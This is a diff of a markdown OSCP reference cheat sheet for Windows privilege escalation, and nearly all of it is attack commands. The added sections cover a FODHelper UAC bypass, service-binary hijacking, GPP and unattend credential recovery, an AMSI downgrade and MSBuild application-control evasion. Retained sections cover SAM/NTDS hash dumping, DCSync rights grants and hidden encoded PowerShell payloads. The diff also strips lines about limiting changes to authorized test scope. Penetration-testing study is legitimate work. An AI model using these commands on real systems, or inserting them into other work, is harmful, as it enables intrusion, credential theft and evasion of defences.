@@ -1,30 +1,26 @@
 ---
-title: "Windows enumeration and privilege escalation"
-tags: [oscp, reference]
+title: Windows enumeration and privilege escalation
+description: Commands preserved from the original reference. Replace angle-bracket
+  placeholders before running; check your installed tool’s help for version-specific
+  options.
+tags:
+  - oscp
+  - reference
 ---
 
 # Windows enumeration and privilege escalation
 
-[Practice methodology](../../README.md#practice-exam-workflow) · [Reference index](00-Reference-Index.md)
+[[README#Practice exam workflow|Practice methodology]] · [[OSCP/Reference/00-Reference-Index|Reference index]]
 
 Commands preserved from the original reference. Replace angle-bracket placeholders before running; check your installed tool’s help for version-specific options.
 
-## Windows Enumeration
+## Windows enumeration
 
 ```powershell
 whoami /all                                                                                                                                      # show user privileges and groups
 systeminfo                                                                                                                                       # show OS, patch, and domain info
 net accounts && net user && net user /domain                                                                                                     # enumerate account policy and users
 Get-LocalUser; Get-LocalGroup; Get-LocalGroupMember <GROUP>                                                                                      # enumerate local users and groups
-net localgroup Administrators                                                                                                                    # list local administrators
-netstat -na                                                                                                                                     # show numeric listening and established connections
-arp -a                                                                                                                                          # inspect this host's ARP neighbor cache
-ipconfig /displaydns                                                                                                                            # inspect the DNS resolver cache
-netsh advfirewall show allprofiles                                                                                                              # inspect firewall profile state
-Get-ChildItem Env:                                                                                                                               # show current environment variables
-Get-Content <FILE> | Select-String -SimpleMatch '<STRING>'                                                                                       # search file contents literally
-findstr /i /c:"<STRING>" <FILE>                                                                                                                 # case-insensitive literal text search
-findstr /i /r "<REGEX>" <FILE>                                                                                                                  # case-insensitive regular-expression search
 Get-Service                                                                                                                                      # list services
 Get-Process                                                                                                                                      # list running processes
 tree /f C:\Users\                                                                                                                                # list user profile files
@@ -42,28 +38,14 @@ dir /a && dir /a:h && powershell ls -force    # reveal hidden files
 Get-ItemProperty "HKLM:\SOFTWARE\Wow6432Node\Microsoft\Windows\CurrentVersion\Uninstall\*" | select displayname    # list installed 32-bit apps
 ```
 
-## .NET Binary Analysis
+## .NET binary analysis
 
 ```bash
 monodis --output=<OUTPUT>.il <ASSEMBLY>.exe    # disassemble .NET assembly to IL for review
 ilspycmd -p -o <OUTPUT_DIR> <ASSEMBLY>.exe     # decompile .NET assembly to C# project
 ```
 
-### Find MSBuild
-
-```cmd
-where /r C:\Windows\Microsoft.NET MSBuild.exe
-where /r "C:\Program Files" MSBuild.exe
-where /r "C:\Program Files (x86)" MSBuild.exe
-```
-
-```powershell
-Get-ChildItem -Path C:\ -Filter MSBuild.exe -Recurse -ErrorAction SilentlyContinue
-```
-
-MSBuild project files can execute inline .NET tasks. Treat a project file as executable content and inspect it before building; first establish whether the relevant runtime and file path are present.
-
-## Windows Credential Harvesting
+## Windows credential harvesting
 
 ```powershell
 cmdkey /list                                                              # list saved Windows credentials
@@ -80,8 +62,12 @@ findstr /si password *.xml *.ini *.txt                                          
 Get-ChildItem -Path C:\ -Include *.kdbx -File -Recurse -ErrorAction SilentlyContinue                                                    # find KeePass databases
 Get-ChildItem -Path C:\Users\<USERNAME>\ -Include *.txt,*.pdf,*.xls,*.xlsx,*.doc,*.docx -File -Recurse -ErrorAction SilentlyContinue    # find user documents
 
-# Unattended setup files may contain provisioning credentials
-Get-ChildItem -Path C:\Windows\Panther,C:\Windows\System32\Sysprep,C:\Windows\Sysprep -Include unattend.xml,unattended.xml,sysprep.xml,sysprep.inf -File -Recurse -ErrorAction SilentlyContinue
+# Unattended install / sysprep leftovers (Base64-encoded, not encrypted, local admin creds)
+type C:\Windows\Panther\Unattend.xml                                               # also Unattended.xml, sysprep.inf, sysprep.xml
+dir /s /b C:\*unattend*.xml C:\*sysprep*.xml 2>nul                                  # hunt for leftover answer files
+
+# Group Policy Preferences (GPP) cpassword in SYSVOL (MS14-025 stops new ones, not old files)
+findstr /S /I cpassword %LOGONSERVER%\sysvol\*.xml                                  # find legacy GPP passwords (decrypt with gpp-decrypt)
 
 # Dump hashes
 reg save hklm\system system.hive                                # save SYSTEM hive
@@ -89,9 +75,23 @@ reg save hklm\sam sam.hive                                      # save SAM hive
 impacket-secretsdump -sam sam.hive -system system.hive LOCAL    # dump local hashes from hives
 ```
 
-Review unattended-install files and backups for credential fields. A value may be base64-encoded rather than encrypted; distinguish encoding from protection and handle recovered credentials as sensitive.
+GPP `cpassword` values use Microsoft's published 32-byte AES key — decrypt with [[OSCP/Reference/Credentials#Group Policy Preferences (GPP)|gpp-decrypt]].
 
-## Windows Privilege Escalation
+## Automated privesc enumeration
+
+```powershell
+# PowerUp — modifiable services/binaries, writable registry autoruns, unattend creds, DLL hijacks
+powershell -ep bypass -c "IEX(gc .\PowerUp.ps1 -Raw); Invoke-AllChecks"
+```
+
+- **PowerUp** (PowerSploit): modifiable service binaries/paths, writable registry keys, autologon creds, DLL-hijack candidates.
+- **BeRoot** — cross-platform misconfiguration finder.
+- **Watson** — missing .NET/KB patches mapped to local exploits.
+- **LOLBAS** — the Windows equivalent of GTFOBins; abuse trusted binaries (for example `bitsadmin` to download/copy/execute). Project: <https://lolbas-project.github.io/>.
+
+Run these alongside WinPEAS / `whoami /priv`; treat every finding as a hypothesis to validate, not proof.
+
+## Windows privilege escalation
 
 ### AlwaysInstallElevated
 
@@ -101,7 +101,7 @@ reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer    # check local-ma
 msiexec /quiet /qn /i <PAYLOAD>.msi                             # silently install MSI payload if both keys are enabled
 ```
 
-### DLL Hijacking
+### DLL hijacking
 
 ```bash
 Get-CimInstance -ClassName win32_service | Select Name,State,PathName | Where-Object {$_.State -like 'Running'}    # list running service paths
@@ -113,7 +113,20 @@ x86_64-w64-mingw32-gcc customdll.cpp --shared -o customdll.dll    # compile mali
 Restart-Service <SERVICE>                                         # restart service to load DLL
 ```
 
-### Unquoted Service Paths
+### Weak service permissions (accesschk)
+
+If your account can reconfigure a service, point its binary at your payload and restart it (runs as the service account, often SYSTEM).
+
+```bash
+whoami /priv                                                        # check privileges first
+accesschk.exe -uwcqv "<USERNAME>" *                                 # services the user can modify (Sysinternals; -accepteula once)
+accesschk.exe -ucqv <SERVICE>                                       # inspect one service's permissions
+sc qc <SERVICE>                                                     # read current BINARY_PATH_NAME
+sc config <SERVICE> binpath= "C:\Windows\Temp\payload.exe"          # repoint the service binary (note the space after binpath=)
+net stop <SERVICE> && net start <SERVICE>                           # restart to execute as the service account
+```
+
+### Unquoted service paths
 
 ```bash
 wmic service get name,pathname | findstr /i /v "C:\Windows\\" | findstr /i /v """        # find unquoted service paths outside Windows
@@ -130,8 +143,9 @@ reg save hklm\system C:\Users\<USERNAME>\system.hive            # copy SYSTEM hi
 reg save hklm\sam C:\Users\<USERNAME>\sam.hive                  # copy SAM hive with backup privilege
 impacket-secretsdump -sam sam.hive -system system.hive LOCAL    # extract hashes from copied hives
 
-# diskshadow method for ntds.dit
-diskshadow /s script.txt                                                # create shadow copy from script
+# diskshadow / vssadmin method for ntds.dit (volume shadow copy)
+vssadmin create shadow /for=C:                                          # create a C: shadow copy, then copy ntds.dit from its device path
+diskshadow /s script.txt                                                # scripted shadow copy (alternative to vssadmin)
 Copy-FileSebackupPrivilege z:\Windows\NTDS\ntds.dit C:\temp\ntds.dit    # copy ntds.dit with backup privilege
 impacket-secretsdump -sam sam -system system -ntds ntds.dit LOCAL       # dump domain hashes offline
 ```
@@ -161,15 +175,6 @@ $Cred = New-Object System.Management.Automation.PSCredential('<DOMAIN>\<USERNAME
 Add-ObjectACL -PrincipalIdentity <USERNAME> -Credential $Cred -Rights DCSync                         # grant DCSync rights
 ```
 
-### PowerUp Enumeration
-
-```powershell
-Import-Module .\PowerUp.ps1
-Invoke-AllChecks    # enumerate common Windows privilege-escalation misconfigurations
-```
-
-Treat automated findings as leads. Confirm the service identity, writable path, trigger, and resulting privilege before attempting a change.
-
 ### Enable RDP / WinRM
 
 ```powershell
@@ -181,7 +186,27 @@ netsh advfirewall firewall set rule group="remote desktop" new enable=yes       
 winrm quickconfig    # enable WinRM listener
 ```
 
-## PowerShell Tricks
+## UAC bypass (FODHelper)
+
+> [!note] Use when you're a member of the local Administrators group but running in a medium-integrity (unelevated) context — `whoami /groups` shows the Administrators SID as *deny-only* / UAC filtered. This gets you to high integrity without a password prompt. Fails if you're not actually an admin.
+
+```powershell
+# Confirm UAC is filtering your admin token
+reg query HKLM\Software\Microsoft\Windows\CurrentVersion\Policies\System /v EnableLUA
+
+# Hijack the ms-settings handler that fodhelper auto-elevates
+reg add HKCU\Software\Classes\ms-settings\shell\open\command /v DelegateExecute /t REG_SZ /f
+reg add HKCU\Software\Classes\ms-settings\shell\open\command /d "C:\Windows\Temp\<PAYLOAD>.exe" /f
+
+fodhelper.exe                                                           # auto-elevates, runs your payload as high integrity
+
+# Cleanup
+reg delete HKCU\Software\Classes\ms-settings /f
+```
+
+UAC has four notification levels: High, Medium (default), Low, Never Notify. Bypass approaches: DLL search-order hijacking, auto-elevating handler hijacks (FODHelper above), social-engineering the consent prompt, and `UACME` (hfiref0x) which bundles 30+ techniques. CVE-2019-1388 works on older hosts. SeImpersonate escalation lives under [[#SeImpersonate / SeAssignPrimaryToken|SeImpersonate → SYSTEM]].
+
+## PowerShell tricks
 
 ```powershell
 Set-ExecutionPolicy remotesigned                                        # allow locally created scripts
@@ -209,4 +234,26 @@ $EncodedText = [Convert]::ToBase64String($Bytes)            # base64 encode payl
 powershell -nop -w hidden -e $EncodedText                   # execute encoded PowerShell payload
 ```
 
-PowerShell remoting requires WinRM to be enabled and reachable; default ports are TCP/5985 (HTTP) and TCP/5986 (HTTPS). `Enable-PSRemoting` configures a listener and firewall rules, so use it only when that change is within the authorized test scope.
+## AV/EDR and application-control bypass
+
+Scope these to the one or two products the target actually runs — recon the AV/EDR first, then test your payloads against a copy in your own lab rather than public scanners (VirusTotal shares samples with vendors).
+
+### AMSI downgrade
+
+AMSI (script-content scanning) was added in PowerShell v3. If v2 is still installed, it runs without AMSI integration:
+
+```powershell
+powershell.exe -Version 2 -nop -w hidden -c "<COMMAND>"    # run under PS v2, which predates AMSI
+```
+
+Bypassing AMSI only defeats script-content scanning — the AV/EDR engine itself still has to be evaded.
+
+### MSBuild inline tasks (application-control bypass)
+
+`MSBuild.exe` ships with the .NET Framework and is Microsoft-signed, so it is frequently allowed by AppLocker/WDAC. It compiles and runs arbitrary C# from an inline task inside a `.csproj`/`.xml` project file — no compiler or separate binary needed:
+
+```cmd
+C:\Windows\Microsoft.NET\Framework64\v4.0.30319\MSBuild.exe <PROJECT>.xml    # compile+run the inline task's C# at build time
+```
+
+Application control (AppLocker, Carbon Black) decides by file path, hash, or signer — so a signed LOLBIN like MSBuild, or relocating/altering a blocked file, can slip past path/hash rules. See [MSBuild inline-task docs](https://learn.microsoft.com/visualstudio/msbuild/msbuild-inline-tasks).
